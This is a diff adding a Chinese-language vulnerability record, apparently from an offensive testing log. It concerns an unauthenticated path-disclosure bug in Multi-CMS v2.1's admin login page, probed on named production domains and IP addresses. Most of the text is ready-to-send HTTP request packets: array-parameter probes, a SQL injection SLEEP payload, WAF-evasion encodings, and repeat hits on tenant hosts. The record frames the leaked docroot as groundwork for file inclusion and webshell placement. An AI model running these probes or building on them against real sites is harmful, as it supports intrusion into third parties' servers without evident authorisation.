@@ -1,0 +1,81 @@
+# Multi-CMS v2.1 /admin/login.php 数组型参数 → PHP Warning 免认证泄露后端绝对路径（core/Database.php:27）
+
+同根因姊妹条目：multi-cms-v2.1-track-php-display-errors-pdo-leak（/track.php PDO 异常回显，泄露 SQLSTATE/列名）。本条为不同入口（后台登录页）+ 不同触发机制（数组强转告警）+ 不同泄露内容（绝对路径/源码文件名/行号），并附 SQL 注入证否记录。
+
+## 前置条件
+- 无需任何凭据。
+- 请求方需能直连目标 443，且 TLS SNI 与 HTTP Host 都带该 vhost 绑定域（源站 go-baijia.com.cn=166.75.91.5；租户宿主按各自绑定域，如 the-mkspo.com.cn=166.75.87.158、app-tqba.com.cn=166.75.88.166）。
+- 目标生产环境 display_errors=On（Multi-CMS v2.1 默认部署即如此，同站群 3 台同型）。
+
+## 步骤与请求包
+
+### 1) 基线：登录页可达且无告警（排除页面固有差异）
+```
+GET /admin/login.php HTTP/1.1
+Host: go-baijia.com.cn
+User-Agent: <UA>
+```
+→ 200 / 2427B / sha256=f23d7903937edcedd338fb80ba1f85f361e5c7a7557cb8d274c23425acd8c435（无告警，作基线）
+
+### 2) 字符串失败对照（正常失败页应同样无告警）
+```
+POST /admin/login.php HTTP/1.1
+Host: go-baijia.com.cn
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 21
+
+username=admin&password=x
+```
+→ 200 / 2474B / sha256=8c033cce54f652c23d66397d16ec90b7ab7a283f5e2723d3d628582516dc1f3d，body 含「用户名或密码错误」，无任何 PHP 告警
+
+### 3) 主判据：数组参数触发 Warning，回显绝对路径与源码文件名
+```
+POST /admin/login.php HTTP/1.1
+Host: go-baijia.com.cn
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 33
+
+username[]=admin&password[]=x
+```
+→ 200 / 2600B / sha256=21c52e3e5887d2e95f476cfb2e7f1eac222caa129502a12123e635e88c0e245a，body 首行：
+```
+<b>Warning</b>:  Array to string conversion in <b>/www/wwwroot/admin.com/core/Database.php</b> on line <b>27</b><br />
+```
+其后为同一失败页。同一行为还证明：username 未经类型校验就直达数据库封装层。
+
+### 4) 负面情报：SQL 注入 / 认证绕过已证否（别再走）
+```
+POST /admin/login.php HTTP/1.1
+Host: go-baijia.com.cn
+Content-Type: application/x-www-form-urlencoded
+
+username=x' OR SLEEP(10)-- -&password=x
+```
+→ 200 / 2474B / sha=8c033cce（与普通失败页同型），elapsed=0.62s（对照 admin 失败页 3.77s / 1.37s，无 SQLSTATE 回显）→ 注入表达式未进入 SQL 执行。引号 / 注释 / 空字节 / 报错注入 / SLEEP 时间盲全部证伪。本漏洞影响限定为信息泄露。
+
+### 5) 站群横向：同代码库租户宿主同型命中
+```
+POST /admin/login.php HTTP/1.1
+Host: the-mkspo.com.cn        （TLS 连 166.75.87.158）
+Content-Type: application/x-www-form-urlencoded
+
+username[]=admin&password[]=x
+```
+→ 200 / 2600B / sha=21c52e3e，Warning 路径与行号逐字节相同。166.75.88.166（Host: app-tqba.com.cn）同样命中。源站 + 两台租户宿主共 3 台逐字节同型（200/2600B sha=21c52e3e），泄露面覆盖站群而非单机。
+
+## 判据
+- 成立：POST 数组参数后，200 响应 body 首行出现 `Warning: Array to string conversion in <绝对路径> on line <N>`。
+- 必须先跑步骤 1/2 两级对照，确认告警仅由数组参数触发（而不是页面本身带告警或统一错误页）。
+
+## 失败时的常见原因
+- 未带正确 SNI/Host → nginx 落默认 vhost 404；IP 直连用 curl --resolve 'go-baijia.com.cn:443:166.75.91.5'（或 urllib3 server_hostname 覆盖）。
+- display_errors 已关 → 数组参数仍被接收（200、失败页），但无 Warning 回显，拿不到路径（此时只能证明参数未做类型校验直达 DB 封装层）。
+- WAF/前置拦 `[]` 语法 → 改 urlencoded 写法 username%5B%5D=admin&password%5B%5D=x。
+- PHP < 8 对数组强转的报错等级/文案不同（7.x 多为 Notice，8.x 为 Warning）→ 判据以「回显含 Array to string conversion + 路径 + 行号」为准，不拘泥 Warning 字样。
+
+## 价值
+- 免认证拿到 docroot 绝对路径 /www/wwwroot/admin.com/ 与源码结构（core/Database.php），给后续 LFI 落点、写马路径、源码结构推断做基线。
+- 站群同型性（逐字节同 sha）说明一台没修则全站群皆可测；反之修复也必须全站群一起改。
+
+## 出处
+2026-11-03，task#4（go-baijia.com.cn）。macOS 工作机直连 TLS（SNI+Host 指定 vhost），python313 requests Session + curl。脚本与逐发回显存档：data/tasks/4/i1014/（probe1014.py / narrow1014.py / time1014.py + *.jsonl + resp_*.html）。
